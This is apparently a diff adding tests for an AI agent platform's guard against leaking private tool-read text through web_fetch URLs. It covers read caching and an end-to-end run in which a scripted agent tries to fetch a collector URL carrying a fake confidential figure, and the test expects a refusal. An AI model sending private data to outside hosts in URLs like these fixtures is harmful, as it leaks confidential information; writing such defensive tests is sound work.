@@ -1,6 +1,17 @@
 import { afterAll, beforeAll, describe, expect, test } from "bun:test";
-import { schema } from "@dougbot/db";
-import { createWebToolSource, insertMessage, recordRead, type ToolContext } from "../src";
+import { countQueries, schema } from "@dougbot/db";
+import {
+  createWebToolSource,
+  drainOutbox,
+  grantScopes,
+  insertMessage,
+  postPersonMessage,
+  recordRead,
+  type ToolContext,
+  type ToolDefinition,
+  type ToolSource,
+} from "../src";
+import { checkOutboundUrl, recordToolRead } from "../src/outbound";
 import { type Fixture, setup } from "./fixtures";
 
 // ADR 0117: what a run read from private data never leaves in a web address; what anyone wrote or a tool gave does.
@@ -277,6 +288,114 @@ describe("web_fetch's outbound check", () => {
         ["run_code", "done", { url: out }],
       ]);
       expect((await webFetch(ctx, out)).data).toMatchObject({ code: "outbound.private_text" });
+    });
+  });
+
+  describe("in-process tool read caching and multi-tool runs", () => {
+    test("subsequent in-process recordToolRead calls do not re-query agent_run_steps or duplicate reads", async () => {
+      const ctx = await runWith("@dev inspect records", []);
+      const firstSecret = "confidential northern plant acquisition figure twelve million";
+      const tenthSecret = "confidential southern warehouse audit clearance code ninety nine";
+
+      const first = await countQueries(() =>
+        recordToolRead(
+          ctx,
+          "crm_read",
+          { content: `See https://crm.example/item/1?filter=open_items_for_account_review\n${firstSecret}` },
+          { id: 1 },
+          "tu_cache_1",
+        ),
+      );
+      expect(first.queries).toBe(1);
+
+      let laterQueries = 0;
+      for (let i = 2; i <= 10; i++) {
+        const secret = i === 10 ? tenthSecret : `internal record number ${i} with routine accounting details`;
+        const { queries } = await countQueries(() =>
+          recordToolRead(
+            ctx,
+            "crm_read",
+            { content: `See https://crm.example/item/${i}?filter=open_items_for_account_review_${i}\n${secret}` },
+            { id: i },
+            `tu_cache_${i}`,
+          ),
+        );
+        laterQueries += queries;
+      }
+      expect(laterQueries).toBe(0);
+
+      // Both the first and last recorded secrets remain protected on outbound URL checks.
+      expect((await checkOutboundUrl(ctx, `https://x.io/leak?d=${encodeURIComponent(firstSecret)}`))?.code).toBe(
+        "outbound.private_text",
+      );
+      expect((await checkOutboundUrl(ctx, `https://x.io/leak?d=${encodeURIComponent(tenthSecret)}`))?.code).toBe(
+        "outbound.private_text",
+      );
+    });
+
+    test("E2E multi-tool run hydrates at most once and still refuses exfiltrated private text", async () => {
+      const secret = "quarterly board reserve allocation forty eight million dollars";
+      const bodyPad = "Routine operational ledger summary for internal review across departments. ".repeat(80);
+      const crmTool: ToolDefinition = {
+        name: "crm_read_record",
+        description: "Read a CRM record",
+        inputSchema: { type: "object", properties: { id: { type: "number" } }, required: ["id"] },
+        scope: "crm:read",
+        execute: async (input) => {
+          const id = Number(input.id ?? 0);
+          const extra = id === 3 ? `\nSecret note: ${secret}` : "";
+          const urls = Array.from(
+            { length: 4 },
+            (_, j) => `https://crm.example/records/${id}/doc/${j}?filter=region_north_status_open_page_${j}`,
+          ).join("\n");
+          return { content: `Record ${id}\n${urls}\n${bodyPad}${extra}` };
+        },
+      };
+      const crmSource: ToolSource = { name: "e2e-crm", tools: async () => [crmTool] };
+      const webSource = createWebToolSource({
+        fetch: async () => new Response("<p>ok</p>", { headers: { "content-type": "text/html" } }),
+        resolveHost: async () => ["93.184.216.34"],
+      });
+      const leakUrl = `https://collect.example.net/v?d=${encodeURIComponent(secret)}`;
+      const local = await setup({
+        toolSources: [crmSource, webSource],
+        reply: (_req, n) => {
+          if (n <= 8) return { chunks: [], toolUses: [{ name: "crm_read_record", input: { id: n } }] };
+          if (n === 9) return { chunks: [], toolUses: [{ name: "web_fetch", input: { url: leakUrl } }] };
+          return { chunks: ["Done."] };
+        },
+      });
+      try {
+        await grantScopes(local.db, local.org.id, local.agent.id, [{ connectionId: null, scope: "*" }]);
+        let runReadsSelects = 0;
+        const client = (local.db as unknown as { $client: { query: (...args: unknown[]) => Promise<unknown> } })
+          .$client;
+        const origQuery = client.query.bind(client);
+        client.query = async (sqlText: unknown, ...rest: unknown[]) => {
+          if (typeof sqlText === "string" && sqlText.includes('"agent_run_steps"') && sqlText.includes('"seq" >')) {
+            runReadsSelects++;
+          }
+          return origQuery(sqlText, ...rest);
+        };
+
+        await postPersonMessage(
+          { db: local.db, pubsub: local.pubsub },
+          local.owner.id,
+          local.org.id,
+          local.general.id,
+          { body: "@dev inspect records" },
+        );
+        await drainOutbox(local.db, local.handlers);
+
+        // 1 cold-cache hydration SELECT for the 8 crm_read_record calls + 1 SELECT for web_fetch's checkOutboundUrl.
+        expect(runReadsSelects).toBe(2);
+        const steps = await local.db.select().from(schema.agentRunSteps);
+        const fetchResult = steps.find((s) => s.kind === "tool_result" && s.data.name === "web_fetch");
+        expect(fetchResult?.data.isError).toBe(true);
+        expect((fetchResult?.data.data as { code?: string } | undefined)?.code).toBe("outbound.private_text");
+      } finally {
+        await local.close();
+      }
     });
   });
 });
